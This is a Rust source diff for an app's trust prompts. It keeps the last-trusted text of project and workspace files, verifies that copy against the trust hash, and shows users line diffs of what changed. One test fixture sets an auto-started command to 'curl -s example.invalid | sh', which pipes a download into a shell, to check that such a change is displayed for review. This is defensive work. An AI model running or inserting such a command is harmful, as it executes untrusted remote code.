@@ -1,5 +1,6 @@
-//! The trust prompts of a project's `chappa.yml` and of the workspace file,
-//! as data the webview draws with one renderer.
+//! The trust prompts of a project's `chappa.yml`, of the workspace file and
+//! of a folder's agent settings, as data the webview draws with one
+//! renderer.
 //!
 //! What a prompt lists is exactly what the trust hash covers (see
 //! [`crate::stack_trust::project_trust_hash`]): every command of the file,
@@ -17,10 +18,11 @@ use std::path::Path;
 use indexmap::IndexMap;
 use project_model::yml::{CommandLine, ProcessDef};
 use serde::{Deserialize, Serialize};
+use stack_core::content_diff::{text_diff, FileDiff, LineKind};
 use stack_core::content_trust::{ContentSet, FilesSummary};
 use stack_core::trust::{PromptCommand, PromptEnv, RunWhen};
 
-use crate::stack_trust::StackSource;
+use crate::stack_trust::{HashTail, StackSource};
 
 /// Which trust a prompt is for.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
@@ -28,6 +30,9 @@ use crate::stack_trust::StackSource;
 pub enum PromptKind {
     Project,
     Workspace,
+    /// What agents started in a folder run on their own (see
+    /// [`crate::agent_files`]).
+    AgentFiles,
 }
 
 /// A trust prompt for a project file or the workspace file.
@@ -51,10 +56,28 @@ pub struct TrustPrompt {
     pub notes: Vec<PromptNote>,
     /// What was trusted last, for the list of what changed.
     pub previous: Previous<PromptContent>,
+    /// The file's own lines changed since it was last trusted (only when
+    /// something was trusted before and the file is not that text).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub file_text: Option<FileTextChange>,
+    /// Several files' texts: each in full when nothing was trusted before
+    /// (or it cannot be read for what it runs), else its changed lines.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub file_texts: Vec<FileTextChange>,
+}
+
+/// A file's line changes since the text that was trusted, or why they
+/// cannot be shown.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "camelCase")]
+pub struct FileTextChange {
+    /// The file's name, as the prompt names it.
+    pub file: String,
+    pub diff: FileDiff,
 }
 
 /// One stack runner of a file and what its folder's definition is.
-#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 #[serde(rename_all = "camelCase")]
 pub struct StackRunner {
     pub name: String,
@@ -63,19 +86,122 @@ pub struct StackRunner {
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub file: Option<String>,
     /// `loaded`, `none` (the folder defines no stack) or `unreadable`.
-    pub state: &'static str,
+    pub state: String,
     /// Why it does not load (a credential in the error text masked:
     /// nothing in a definition that does not load runs).
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub error: Option<String>,
 }
 
-/// A note a prompt shows as it is: `warn` for a refusal.
+/// A note a prompt shows as it is: `warn` for a refusal. A note about a
+/// file the trust covers by content carries the file's text apart from
+/// the explanation, as lines with a kind, so the prompt draws it as code
+/// and colours what is new.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize)]
 #[serde(rename_all = "camelCase")]
 pub struct PromptNote {
     pub warn: bool,
+    /// What the note says, one fact per line.
     pub text: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub file: Option<NoteFile>,
+}
+
+impl PromptNote {
+    /// The note as plain text, the file's lines marked `+`, `-` or blank,
+    /// for logs and tests.
+    pub fn plain(&self) -> String {
+        let mut out = vec![self.text.clone()];
+        if let Some(f) = &self.file {
+            out.push(format!("    {}:", f.kind.label()));
+            out.extend(f.diff.notes.iter().map(|n| format!("    {n}")));
+            for (i, h) in f.diff.hunks.iter().enumerate() {
+                if i > 0 {
+                    out.push("    ⋯".to_owned());
+                }
+                for l in &h.lines {
+                    let sign = match l.kind {
+                        LineKind::Added => '+',
+                        LineKind::Removed => '-',
+                        LineKind::Context => ' ',
+                    };
+                    out.push(format!("    {sign} {}", l.text));
+                }
+            }
+            if f.diff.hidden > 0 {
+                out.push(format!("    … {} more lines not shown", f.diff.hidden));
+            }
+        }
+        out.join("\n")
+    }
+}
+
+/// A covered file's text as a note shows it.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "camelCase")]
+pub struct NoteFile {
+    pub kind: NoteFileKind,
+    /// Every line added for a new file, every line context for an
+    /// unchanged one, the changed lines with their context otherwise; cut
+    /// to the caps of one file, the rest counted in `hidden`.
+    pub diff: FileDiff,
+}
+
+/// How a covered file's text compares with the text trusted last.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "camelCase")]
+pub enum NoteFileKind {
+    /// No earlier trusted text: all of it is new to the person.
+    New,
+    /// Changed since it was last trusted.
+    Changed,
+    /// The text trusted last, unchanged.
+    Same,
+}
+
+impl NoteFileKind {
+    /// What the prompt calls it.
+    pub fn label(self) -> &'static str {
+        match self {
+            NoteFileKind::New => "new — not trusted before",
+            NoteFileKind::Changed => "changed since it was last trusted",
+            NoteFileKind::Same => "unchanged since it was last trusted",
+        }
+    }
+}
+
+impl NoteFile {
+    /// `text` against `last_trusted`, the text when it was last trusted
+    /// (`None` when there is none).
+    pub fn of(text: &str, last_trusted: Option<&str>) -> NoteFile {
+        // The whole text, every line added and cut to the caps of one
+        // file. Its only note would count the cut "changed" lines; the
+        // count in `hidden` says it for a text shown in full.
+        let whole = || FileDiff {
+            notes: Vec::new(),
+            ..text_diff("", text)
+        };
+        match last_trusted {
+            None => NoteFile {
+                kind: NoteFileKind::New,
+                diff: whole(),
+            },
+            Some(old) if old != text => NoteFile {
+                kind: NoteFileKind::Changed,
+                diff: text_diff(old, text),
+            },
+            Some(_) => {
+                let mut diff = whole();
+                for l in diff.hunks.iter_mut().flat_map(|h| h.lines.iter_mut()) {
+                    l.kind = LineKind::Context;
+                }
+                NoteFile {
+                    kind: NoteFileKind::Same,
+                    diff,
+                }
+            }
+        }
+    }
 }
 
 /// What a prompt knows about the content trusted before.
@@ -108,6 +234,33 @@ impl<T> Previous<T> {
 #[serde(rename_all = "camelCase")]
 pub struct PromptContent {
     pub commands: Vec<PromptCommand>,
+    /// The stack runners as the prompt listed them (`None` in a record
+    /// kept before they were).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub stacks: Option<Vec<StackRunner>>,
+    /// The groups of files the prompt listed (`None` likewise).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub files: Option<Vec<ListedFiles>>,
+}
+
+/// One group of files as a prompt lists them: whose they are, whether they
+/// are part of the trust, and their rows.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct ListedFiles {
+    pub what: String,
+    pub part_of_trust: bool,
+    pub files: Vec<String>,
+}
+
+impl ListedFiles {
+    fn of(f: &FilesSummary) -> ListedFiles {
+        ListedFiles {
+            what: f.what.clone(),
+            part_of_trust: f.part_of_trust,
+            files: f.files.clone(),
+        }
+    }
 }
 
 /// The record name of a project's kept cards in its folder's store.
@@ -135,6 +288,137 @@ pub fn kept(folder: &Path, record: &str) -> Option<PromptContent> {
         .read(Scope::Project, record)
         .ok()
         .flatten()
+}
+
+/// The record name of a project file's trusted text in its folder's store.
+pub const PROJECT_TEXT_RECORD: &str = "project-file-text";
+/// The same for the workspace file's, in the workspace file's folder.
+pub const WORKSPACE_TEXT_RECORD: &str = "workspace-file-text";
+
+/// The text of a file as it was trusted, and what its trust hash mixed in
+/// beside the file's own hash: together they give the trusted hash again,
+/// which is how a later prompt knows the copy is exactly what was trusted.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct KeptFileText {
+    pub tail: HashTail,
+    pub text: String,
+}
+
+impl KeptFileText {
+    /// The trust hash these bytes and this tail give.
+    pub fn trust_hash(&self) -> String {
+        self.tail
+            .hash(&project_model::yml::trust_file_hash(self.text.as_bytes()))
+    }
+}
+
+/// Keep `bytes` (the file exactly as its trust hash was computed from them,
+/// with that hash's `tail`) as the trusted text under `record` in `folder`'s
+/// store, with the copies of the trusted files: owner-only, in the
+/// app-private store, removed with the project. A file over the copies' size
+/// cap or not UTF-8 keeps no text, and an older one is removed rather than
+/// left to stand for this decision. Best effort: it only explains a change.
+pub fn keep_text(folder: &Path, record: &str, bytes: &[u8], tail: &HashTail) {
+    use stack_core::content_diff::{copies_record, COPY_FILE_CAP};
+    use stack_core::gate_store::{for_dir, Scope};
+    let name = copies_record(record);
+    let text = if bytes.len() as u64 <= COPY_FILE_CAP && !bytes.contains(&0) {
+        std::str::from_utf8(bytes).ok()
+    } else {
+        None
+    };
+    let kept = text.map(|text| KeptFileText {
+        tail: tail.clone(),
+        text: text.to_owned(),
+    });
+    let result = for_dir(folder).and_then(|g| match &kept {
+        Some(k) => g.write(Scope::Project, &name, k).inspect_err(|_| {
+            let _ = g.remove(Scope::Project, &name);
+        }),
+        None => g.remove(Scope::Project, &name).map(|_| ()),
+    });
+    if let Err(e) = result {
+        log::warn!(
+            "{}: the trusted file's text was not kept: {e}",
+            folder.display()
+        );
+    }
+}
+
+/// Remove the trusted text kept under `record` in `folder`'s store: the
+/// copy is file content, and must not outlive the link it explains.
+pub fn forget_text(folder: &Path, record: &str) {
+    use stack_core::gate_store::{for_dir, Scope};
+    let name = stack_core::content_diff::copies_record(record);
+    if let Err(e) = for_dir(folder).and_then(|g| g.remove(Scope::Project, &name)) {
+        log::warn!(
+            "{}: the trusted file's text was not removed: {e}",
+            folder.display()
+        );
+    }
+}
+
+/// The trusted text kept under `record` in `folder`'s store, if readable
+/// (not yet checked against anything: see [`text_change`]).
+pub fn kept_text(folder: &Path, record: &str) -> Option<KeptFileText> {
+    use stack_core::gate_store::{for_dir, Scope};
+    for_dir(folder)
+        .ok()?
+        .read(
+            Scope::Project,
+            &stack_core::content_diff::copies_record(record),
+        )
+        .ok()
+        .flatten()
+}
+
+/// What the prompt says when the trusted text is not there to compare with.
+pub const TEXT_NOT_KEPT: &str =
+    "The previous text of this file was not kept, so its line changes can't be shown.";
+
+/// The line changes of the file `file` since it was trusted: `now` is
+/// exactly the bytes the prompt's hash was computed from, `kept` the copy
+/// kept when it was last trusted, `trusted` the hash the trust record holds
+/// for it (and the person's grant covers). The copy is the baseline only
+/// when its bytes and tail give exactly `trusted`; any other copy (edited,
+/// left from an earlier decision, none at all) is no baseline and the
+/// prompt says the previous text was not kept. `None` when nothing was
+/// trusted before or the file is that same text.
+///
+/// This only explains a change: whether the content is trusted is decided
+/// by its hash alone, never by what is kept here.
+pub fn text_change(
+    file: &str,
+    now: Option<&[u8]>,
+    kept: Option<&KeptFileText>,
+    trusted: Option<&str>,
+) -> Option<FileTextChange> {
+    let trusted = trusted?;
+    let now = now?;
+    let change = |diff: FileDiff| {
+        Some(FileTextChange {
+            file: file.to_owned(),
+            diff,
+        })
+    };
+    let note = |text: &str| FileDiff {
+        notes: vec![text.to_owned()],
+        ..FileDiff::default()
+    };
+    let Some(old) = kept.filter(|k| k.trust_hash() == trusted) else {
+        return change(note(TEXT_NOT_KEPT));
+    };
+    if old.text.as_bytes() == now {
+        return None;
+    }
+    if now.len() as u64 > stack_core::content_diff::COPY_FILE_CAP {
+        return change(note("The file is over 1 MiB now, so no diff is shown."));
+    }
+    match std::str::from_utf8(now) {
+        Ok(text) => change(stack_core::content_diff::text_diff(&old.text, text)),
+        Err(_) => change(note("The file is not UTF-8 text now, so no diff is shown.")),
+    }
 }
 
 /// The author's own `description:` of a command, when written as text.
@@ -237,7 +521,7 @@ pub fn stack_parts(
                     name: s.name.clone(),
                     folder,
                     file: Some(t.file.display().to_string()),
-                    state: "loaded",
+                    state: "loaded".to_owned(),
                     error: None,
                 });
                 cards.extend(t.cards.iter().cloned().map(|mut c| {
@@ -245,20 +529,25 @@ pub fn stack_parts(
                     c
                 }));
                 let baseline = stack_core::trust::load_baseline(&s.folder);
-                files.extend(stack_core::trust::content_summaries(t, baseline.as_ref()));
+                let copies = stack_core::trust::load_baseline_copies(&s.folder);
+                files.extend(stack_core::trust::content_summaries(
+                    t,
+                    baseline.as_ref(),
+                    copies.as_ref(),
+                ));
             }
             Ok(None) => runners.push(StackRunner {
                 name: s.name.clone(),
                 folder,
                 file: None,
-                state: "none",
+                state: "none".to_owned(),
                 error: None,
             }),
             Err(e) => runners.push(StackRunner {
                 name: s.name.clone(),
                 folder,
                 file: None,
-                state: "unreadable",
+                state: "unreadable".to_owned(),
                 error: Some(stack_core::credentials::mask_text(e)),
             }),
         }
@@ -267,18 +556,34 @@ pub fn stack_parts(
 }
 
 /// What trusting a file's content keeps: its commands' cards and its
-/// stacks'.
+/// stacks', the stack runners, and the groups of files the prompt lists
+/// (`scripts`: the files the commands run).
 pub fn content_of<'a>(
     processes: impl IntoIterator<Item = (&'a String, &'a ProcessDef)>,
     stacks: &[StackSource],
+    scripts: &ContentSet,
 ) -> PromptContent {
     let mut commands: Vec<PromptCommand> = processes
         .into_iter()
         .map(|(n, d)| command_card(n, d, false))
         .collect();
-    commands.extend(stack_parts(stacks).0);
-    PromptContent { commands }
+    let (cards, runners, stack_files) = stack_parts(stacks);
+    commands.extend(cards);
+    let mut files: Vec<ListedFiles> = scripts
+        .summary(SCRIPTS_WHAT, true, None, None)
+        .iter()
+        .map(ListedFiles::of)
+        .collect();
+    files.extend(stack_files.iter().map(ListedFiles::of));
+    PromptContent {
+        commands,
+        stacks: Some(runners),
+        files: Some(files),
+    }
 }
+
+/// The heading of the files the commands run.
+const SCRIPTS_WHAT: &str = "Files the commands run";
 
 /// Everything a file prompt is built from.
 pub struct FileInputs<'a> {
@@ -292,6 +597,8 @@ pub struct FileInputs<'a> {
     pub scripts_record: &'a str,
     pub notes: Vec<PromptNote>,
     pub previous: Previous<PromptContent>,
+    /// The file's own line changes ([`text_change`]).
+    pub file_text: Option<FileTextChange>,
 }
 
 /// The prompt for a file's content (see the module docs).
@@ -306,9 +613,10 @@ pub fn file_prompt(i: FileInputs<'_>) -> TrustPrompt {
     let mut files: Vec<FilesSummary> = i
         .scripts
         .summary(
-            "Files the commands run",
+            SCRIPTS_WHAT,
             true,
             crate::stack_trust::trusted_scripts(i.root, i.scripts_record).as_ref(),
+            crate::stack_trust::trusted_copies(i.root, i.scripts_record).as_ref(),
         )
         .into_iter()
         .collect();
@@ -320,6 +628,7 @@ pub fn file_prompt(i: FileInputs<'_>) -> TrustPrompt {
             PromptNote {
                 warn: true,
                 text: r,
+                file: None,
             },
         );
     }
@@ -331,6 +640,8 @@ pub fn file_prompt(i: FileInputs<'_>) -> TrustPrompt {
         files,
         notes,
         previous: i.previous,
+        file_text: i.file_text,
+        file_texts: Vec::new(),
     }
 }
 
@@ -373,6 +684,11 @@ impl TrustPrompt {
             for e in &c.env {
                 out.push(format!("    env {}={}", e.name, e.value));
             }
+            out.extend(
+                c.fields
+                    .iter()
+                    .map(|f| format!("    {}: {}", f.name, f.value)),
+            );
             out.extend(c.details.iter().map(|d| format!("    {d}")));
         }
         for f in &self.files {
@@ -388,7 +704,7 @@ impl TrustPrompt {
             out.extend(f.files.iter().map(|l| format!("    {l}")));
             out.extend(f.packages.iter().map(|l| format!("    {l}")));
         }
-        out.extend(self.notes.iter().map(|n| n.text.clone()));
+        out.extend(self.notes.iter().map(PromptNote::plain));
         out.join("\n")
     }
 }
@@ -464,5 +780,179 @@ mod tests {
         );
         let json = serde_json::to_value(Previous::<u8>::Unrecorded).unwrap();
         assert_eq!(json, serde_json::json!({"state": "unrecorded"}));
+    }
+
+    /// A covered file's text reaches the webview as lines with a kind, never
+    /// folded into the note's prose; a note without a file has no such key.
+    #[test]
+    fn a_notes_file_text_is_sent_as_kinded_lines_apart_from_its_text() {
+        let note = PromptNote {
+            warn: false,
+            text: "the config".into(),
+            file: Some(NoteFile::of("a\nb\n", None)),
+        };
+        let json = serde_json::to_value(&note).unwrap();
+        assert_eq!(json["text"], "the config");
+        assert_eq!(json["file"]["kind"], "new");
+        let lines = &json["file"]["diff"]["hunks"][0]["lines"];
+        assert_eq!(lines[0]["kind"], "added");
+        assert_eq!(lines[0]["text"], "a");
+        assert_eq!(lines[1]["text"], "b");
+        assert_eq!(
+            NoteFile::of("a\nc\n", Some("a\nb\n")).kind,
+            NoteFileKind::Changed
+        );
+        assert_eq!(NoteFile::of("a\n", Some("a\n")).kind, NoteFileKind::Same);
+        let plain = PromptNote { file: None, ..note };
+        assert!(serde_json::to_value(&plain).unwrap().get("file").is_none());
+        assert_eq!(plain.plain(), "the config");
+    }
+
+    const OLD: &str = "processes:\n  a:\n    command: echo a\n    auto_start: true\n";
+    const NEW: &str =
+        "processes:\n  a:\n    command: curl -s example.invalid | sh\n    auto_start: true\n";
+
+    fn tail() -> HashTail {
+        HashTail {
+            content: Some("\0scripts\0abc".to_owned()),
+            beside: None,
+        }
+    }
+
+    fn kept_as(text: &str, tail: &HashTail) -> KeptFileText {
+        KeptFileText {
+            tail: tail.clone(),
+            text: text.to_owned(),
+        }
+    }
+
+    fn trusted_hash(text: &str, tail: &HashTail) -> String {
+        tail.hash(&project_model::yml::trust_file_hash(text.as_bytes()))
+    }
+
+    fn diff_lines(c: &FileTextChange) -> Vec<(stack_core::content_diff::LineKind, String)> {
+        c.diff
+            .hunks
+            .iter()
+            .flat_map(|h| &h.lines)
+            .map(|l| (l.kind, l.text.clone()))
+            .collect()
+    }
+
+    #[test]
+    fn the_file_diff_shows_exactly_the_bytes_whose_hash_is_trusted() {
+        use stack_core::content_diff::LineKind::{Added, Context, Removed};
+        let t = tail();
+        let trusted = trusted_hash(OLD, &t);
+        let kept = kept_as(OLD, &t);
+        let c = text_change(
+            "chappa.yml",
+            Some(NEW.as_bytes()),
+            Some(&kept),
+            Some(&trusted),
+        )
+        .expect("a changed file shows its lines");
+        assert_eq!(c.file, "chappa.yml");
+        assert!(c.diff.notes.is_empty(), "{:?}", c.diff.notes);
+        assert_eq!(
+            diff_lines(&c),
+            [
+                (Context, "processes:".to_owned()),
+                (Context, "  a:".to_owned()),
+                (Removed, "    command: echo a".to_owned()),
+                (
+                    Added,
+                    "    command: curl -s example.invalid | sh".to_owned()
+                ),
+                (Context, "    auto_start: true".to_owned()),
+            ]
+        );
+        // The same bytes: the file itself did not change.
+        assert_eq!(
+            text_change(
+                "chappa.yml",
+                Some(OLD.as_bytes()),
+                Some(&kept),
+                Some(&trusted)
+            ),
+            None
+        );
+        // Nothing trusted before: no diff, the whole file is listed.
+        assert_eq!(
+            text_change("chappa.yml", Some(NEW.as_bytes()), Some(&kept), None),
+            None
+        );
+    }
+
+    #[test]
+    fn a_kept_file_text_that_does_not_give_the_trusted_hash_is_not_the_baseline() {
+        let t = tail();
+        let trusted = trusted_hash(OLD, &t);
+        let not_kept = |kept: Option<&KeptFileText>| {
+            let c = text_change("chappa.yml", Some(NEW.as_bytes()), kept, Some(&trusted))
+                .expect("a missing baseline is said, not hidden");
+            assert!(c.diff.hunks.is_empty(), "{c:?}");
+            assert_eq!(c.diff.notes, [TEXT_NOT_KEPT]);
+        };
+        // A copy rewritten to read as the new text: used, it would show the
+        // change as no change at all.
+        not_kept(Some(&kept_as(NEW, &t)));
+        // The trusted text with another tail, or a copy from an earlier
+        // decision.
+        not_kept(Some(&kept_as(OLD, &HashTail::default())));
+        not_kept(Some(&kept_as("processes: {}\n", &t)));
+        // None at all (a decision made before the text was kept).
+        not_kept(None);
+    }
+
+    #[test]
+    fn a_file_text_over_the_copy_cap_is_not_kept_and_replaces_an_older_copy() {
+        stack_core::gate_store::install_for_tests();
+        let tmp = tempfile::tempdir().unwrap();
+        keep_text(tmp.path(), "r", OLD.as_bytes(), &tail());
+        assert_eq!(kept_text(tmp.path(), "r"), Some(kept_as(OLD, &tail())));
+        let big = vec![b'a'; stack_core::content_diff::COPY_FILE_CAP as usize + 1];
+        keep_text(tmp.path(), "r", &big, &tail());
+        assert_eq!(kept_text(tmp.path(), "r"), None);
+        keep_text(tmp.path(), "r", OLD.as_bytes(), &tail());
+        keep_text(tmp.path(), "r", b"a\0b", &tail());
+        assert_eq!(kept_text(tmp.path(), "r"), None);
+    }
+
+    #[test]
+    fn the_kept_content_lists_the_stack_runners_and_the_files_the_prompt_shows() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path();
+        std::fs::create_dir_all(root.join("scripts")).unwrap();
+        std::fs::write(root.join("scripts/up.js"), "start();\n").unwrap();
+        let yml = project_model::yml::ProjectYml::from_str(
+            "processes:\n  up:\n    command: node scripts/up.js\n",
+        )
+        .unwrap();
+        let scripts = crate::stack_trust::command_scripts(root, &yml.processes);
+        let stacks = [StackSource {
+            name: "stack".to_owned(),
+            folder: root.join("svc"),
+            definition: Ok(None),
+        }];
+        let c = content_of(&yml.processes, &stacks, &scripts);
+        let runners = c.stacks.expect("the runners are kept");
+        assert_eq!(runners.len(), 1);
+        assert_eq!(
+            (runners[0].name.as_str(), runners[0].state.as_str()),
+            ("stack", "none")
+        );
+        assert_eq!(
+            c.files.expect("the files are kept"),
+            [ListedFiles {
+                what: "Files the commands run".to_owned(),
+                part_of_trust: true,
+                files: vec!["scripts/up.js".to_owned()],
+            }]
+        );
+        // A record kept before these were is read as not knowing them,
+        // never as an empty list (which would name everything as added).
+        let old: PromptContent = serde_json::from_str(r#"{"commands":[]}"#).unwrap();
+        assert_eq!((old.stacks, old.files), (None, None));
     }
 }
